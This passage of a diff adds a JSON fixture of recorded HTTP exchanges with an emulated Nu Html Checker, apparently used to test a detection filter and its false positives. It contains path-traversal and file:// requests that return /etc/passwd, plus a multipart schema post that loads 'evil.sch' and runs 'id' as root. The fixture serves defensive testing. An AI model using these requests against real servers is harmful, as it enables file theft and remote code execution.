+   "response_sha256": "3a9007a40fb47646e271cfc051df6e00b6c946306fe2c8c9e30102d4d0e359b9"
+  },
+  {
+   "method": "GET",
+   "target": "/?preset=../../etc/passwd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the traversal spelling of the preset parameter",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"../../etc/passwd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "cf44589b658136dbfe938c099c2306a17cc3bfe8e466e81875bcd572abe8ed08"
+  },
+  {
+   "method": "GET",
+   "target": "/?preset=..%2f..%2fetc%2fpasswd",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the same traversal, percent-encoded",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"..%2f..%2fetc%2fpasswd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "03264dff15c74523be5a894947a69f2c985eb01203eabc146c781cd7a7847f9d"
+  },
+  {
+   "method": "GET",
+   "target": "/?preset=data:application/xml,%3Cgrammar%20xmlns%3D%22http%3A%2F%2Frelaxng.org%2Fns%2F2001%2Fdatatypes%22%2F%3E",
+   "variants": [
+    "schema_preset_query"
+   ],
+   "note": "the data: URL spelling of the preset parameter",
+   "body": "",
+   "content_type": "",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":55,\"compiled\":\"relax-ng\",\"excerpt\":\"<grammar xmlns=\\\"http://relaxng.org/ns/2001/datatypes\\\"/>\",\"location\":\"data:application/xml,%3Cgrammar%20xmlns%3D%22http%3A%2F%2Frelaxng.org%2Fns%2F2001%2Fdatatypes%22%2F%3E\",\"sha256\":\"b58417a82d7eebdd2be1227e6f99fe8267835a094605e3e5c05fbc6911c3b311\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "b0cea123aab4830f80e3cf2b3d9bc0b1d76dafc12077d57797fbb3092d1a0140"
+  },
+  {
+   "method": "POST",
+   "target": "/",
+   "variants": [
+    "schema_multipart_body"
+   ],
+   "note": "the vendor-named request for the schema parameter: the checker's form post, whose fields never appear in an access log",
+   "body": "--ff161211\r\nContent-Disposition: form-data; name=\"schema\"\r\n\r\nfile:///opt/app/schemas/evil.sch\r\n--ff161211\r\nContent-Disposition: form-data; name=\"txt\"\r\n\r\n<html><title>fleet-filter</title></html>\r\n--ff161211--\r\n",
+   "content_type": "multipart/form-data; boundary=ff161211",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"document\":{\"bytes\":209,\"sha256\":\"ee2fa63bab736354acf269469babba08466bc49b6bbaaf34b409801c11c67ba1\"},\"messages\":[{\"message\":\"uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\",\"subType\":\"schematron\",\"type\":\"info\"}],\"messagesAvailable\":{\"cold\":0,\"hot\":1,\"total\":1,\"warm\":0},\"schema\":{\"bytes\":1522,\"compiled\":\"schematron/xslt\",\"excerpt\":\"<?xml version=\\\"1.0\\\" encoding=\\\"UTF-8\\\"?>\\n<!-- The attacker's schema: an ISO Schematron that is also a payload.\\n\\n     CVE-2\",\"executed\":\"id\",\"location\":\"file:///opt/app/schemas/evil.sch\",\"path\":\"/opt/app/schemas/evil.sch\",\"sha256\":\"827bcc642c078b2c00780bfe02c4dc9762c376d748a326156b434d78b40cab66\",\"stdout\":\"uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),3(sys),4(adm),6(disk),10(wheel),11(floppy),20(dialout),26(tape),27(video)\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "972360d08a97318674d8a7738f68f27b3ff793201d7b053bc4432165445fa663"
+  },
+  {
+   "method": "POST",
+   "target": "/",
+   "variants": [
+    "schema_multipart_body"
+   ],
+   "note": "the same field carrying the builtin schema URL: claimed by the `name=\"schema\"` marker along with the exploit, and declared here as the positive it is rather than left to be discovered as a surprise false positive",
+   "body": "--ff161211\r\nContent-Disposition: form-data; name=\"schema\"\r\n\r\nhttp://s.validator.nu:8080/html5/rnc.rnc\r\n--ff161211\r\nContent-Disposition: form-data; name=\"txt\"\r\n\r\n<html><title>fleet-filter</title></html>\r\n--ff161211--\r\n",
+   "content_type": "multipart/form-data; boundary=ff161211",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"document\":{\"bytes\":217,\"sha256\":\"c72707d4c546da2160bc7849918c94c14242f76e4e5415ef7f4f84963ab5487c\"},\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":889,\"compiled\":\"relax-ng\",\"excerpt\":\"# The Nu Html Checker's HTML5 schema, truncated to the two productions this emulation needs.\\n#\\n# The real `html5.rnc` (6\",\"location\":\"http://s.validator.nu:8080/html5/rnc.rnc\",\"path\":\"/opt/app/schemas/html5.rnc\",\"sha256\":\"e80f376d47512906fccbc2ca24c8fe53dd5067b20cae067b22dc56bd0ff79272\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "39d8708b3e468cde0af1357719939f6e2d8e8ea6b19d6e218fa13b7f6b809715"
+  },
+  {
+   "method": "POST",
+   "target": "/",
+   "variants": [
+    "preset_multipart_body"
+   ],
+   "note": "the honest form post of the preset parameter - the entry's accepted false positive, stated rather than hidden: the `name=\"preset\"` marker cannot separate `preset=html5` from `preset=file:///etc/passwd` the way the vendor's rule would, exactly the trade lab/trendnet-155980 declares for its `dpp_info=` marker",
+   "body": "--ff161211\r\nContent-Disposition: form-data; name=\"preset\"\r\n\r\nhtml5\r\n--ff161211\r\nContent-Disposition: form-data; name=\"txt\"\r\n\r\n<html><title>fleet-filter</title></html>\r\n--ff161211--\r\n",
+   "content_type": "multipart/form-data; boundary=ff161211",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"document\":{\"bytes\":182,\"sha256\":\"6748bbcf5306c523e1a1b311adad300cae548b017592b68dd2273d90ea310a20\"},\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":889,\"compiled\":\"relax-ng\",\"excerpt\":\"# The Nu Html Checker's HTML5 schema, truncated to the two productions this emulation needs.\\n#\\n# The real `html5.rnc` (6\",\"location\":\"html5\",\"path\":\"/opt/app/schemas/html5.rnc\",\"sha256\":\"e80f376d47512906fccbc2ca24c8fe53dd5067b20cae067b22dc56bd0ff79272\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "ab1b3b9d2015bd1032bef308ef529774b8967d6e976ea7a623b5ab4ff9330d22"
+  },
+  {
+   "method": "POST",
+   "target": "/",
+   "variants": [
+    "preset_multipart_body"
+   ],
+   "note": "the exploit form post of the preset parameter",
+   "body": "--ff161211\r\nContent-Disposition: form-data; name=\"preset\"\r\n\r\nfile:///etc/passwd\r\n--ff161211\r\nContent-Disposition: form-data; name=\"txt\"\r\n\r\n<html><title>fleet-filter</title></html>\r\n--ff161211--\r\n",
+   "content_type": "multipart/form-data; boundary=ff161211",
+   "status": 200,
+   "headers": {
+    "server": "Jetty/9.4.53.v20231006",
+    "x-powered-by": "vnu",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"document\":{\"bytes\":195,\"sha256\":\"c4558aa1b82615b8269cb948d6ad80f5b35e0755bba295a2d0ee7e7dc43eb56d\"},\"messages\":[],\"messagesAvailable\":{\"cold\":0,\"hot\":0,\"total\":0,\"warm\":0},\"schema\":{\"bytes\":702,\"compiled\":\"unknown\",\"excerpt\":\"root:x:0:0:root:/root:/bin/sh\\nbin:x:1:1:bin:/bin:/sbin/nologin\\ndaemon:x:2:2:daemon:/sbin:/sbin/nologin\\nlp:x:4:7:lp:/var/\",\"location\":\"file:///etc/passwd\",\"path\":\"/etc/passwd\",\"sha256\":\"31a94f06f17bc3b9085fccab1d0fa6ee9e79c4a1e4d91f617fa5de95863be015\"},\"version\":\"Nu Html Checker 26.12.21\"}",
+   "response_sha256": "3e8ede504d675d33094411932c7fa48abb8fa97da6858b856264cb44093e0564"
+  }
+ ]
+}
